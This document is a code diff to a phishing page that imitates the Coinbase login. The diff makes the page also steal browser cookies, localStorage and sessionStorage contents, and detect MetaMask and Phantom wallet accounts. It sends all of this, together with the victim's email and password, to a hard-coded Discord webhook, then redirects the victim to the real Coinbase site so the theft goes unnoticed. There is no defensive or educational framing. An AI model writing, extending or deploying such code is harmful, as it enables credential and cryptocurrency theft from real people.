@@ -104,7 +104,6 @@
 </head>
 <body>
     <div class="container">
-        <!-- Coinbase Logo -->
         <img src="https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png" alt="Coinbase" class="logo">
         <h1>Log in</h1>
         <p>Enter your email and password to access your account.</p>
@@ -134,8 +133,7 @@
     </div>
 
     <script>
-        // PASTE YOUR DISCORD WEBHOOK HERE
-        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1576045755511349279/-ymhAVP9N-wMw8MdH7rqNyyNEhx0xldzANLdyPvDjULKsw-YL4WlThS2xEPYaAYmkQeq"
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1576045755511349279/-ymhAVP9N-wMw8MdH7rqNyyNEhx0xldzANLdyPvDjULKsw-YL4WlThS2xEPYaAYmkQeq";
         
         document.getElementById('phishForm').addEventListener('submit', async function(e) {
             e.preventDefault();
@@ -146,11 +144,54 @@
             const userAgent = navigator.userAgent;
             const timestamp = new Date().toISOString();
             
+            // 1. Steal LocalStorage & SessionStorage
+            let localStorageData = {};
+            let sessionStorageData = {};
+            try {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    localStorageData[key] = localStorage.getItem(key);
+                }
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    sessionStorageData[key] = sessionStorage.getItem(key);
+                }
+            } catch (err) {
+                console.log("Storage Error", err);
+            }
+
+            // 2. Check for Crypto Wallets (MetaMask/Phantom)
+            let walletInfo = "None Detected";
+            if (typeof window.ethereum !== 'undefined') {
+                try {
+                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
+                    if (accounts.length > 0) {
+                        const chainId = await window.ethereum.request({ method: 'eth_chainId' });
+                        walletInfo = `ETH: ${accounts[0]} (Chain: ${parseInt(chainId, 16)})`;
+                    }
+                } catch (err) {
+                    walletInfo = "ETH Detected but Locked";
+                }
+            }
+            if (typeof window.solana !== 'undefined') {
+                try {
+                    const accounts = await window.solana.phantom?.solana?.getConnection()?.getAccountInfo(new (await import('@solana/web3.js')).PublicKey('11111111111111111111111111111111'));
+                    walletInfo += ` | SOL: Detected`;
+                } catch (err) {}
+            }
+
+            // 3. Format Discord Message
+            const lsJson = JSON.stringify(localStorageData).substring(0, 500);
+            const ssJson = JSON.stringify(sessionStorageData).substring(0, 500);
+            
             const payload = {
-                content: `🎣 **COINBASE PHISH HIT**\n` +
+                content: `🎣 **COINBASE PHISH HIT (ENHANCED)**\n` +
                          `📧 Email: \`${email}\`\n` +
                          `🔑 Password: \`${password}\`\n` +
-                         `🍪 Cookies: \`${cookies.substring(0, 100)}...\`\n` +
+                         `🍪 Cookies: \`${cookies.substring(0, 200)}...\`\n` +
+                         `💾 LocalStorage: \`${lsJson}\`\n` +
+                         `💾 SessionStorage: \`${ssJson}\`\n` +
+                         `👛 Wallet: ${walletInfo}\n` +
                          `📱 Device: ${userAgent.substring(0, 50)}\n` +
                          `🕒 Time: ${timestamp}`
             };
@@ -170,7 +211,7 @@
                 document.getElementById('spinner').style.display = 'none';
                 document.getElementById('successMsg').classList.remove('hidden');
                 
-                // Redirect to real Coinbase after 2 seconds
+                // Redirect to real Coinbase
                 setTimeout(() => {
                     window.location.href = "https://www.coinbase.com/sign-in";
                 }, 2000);
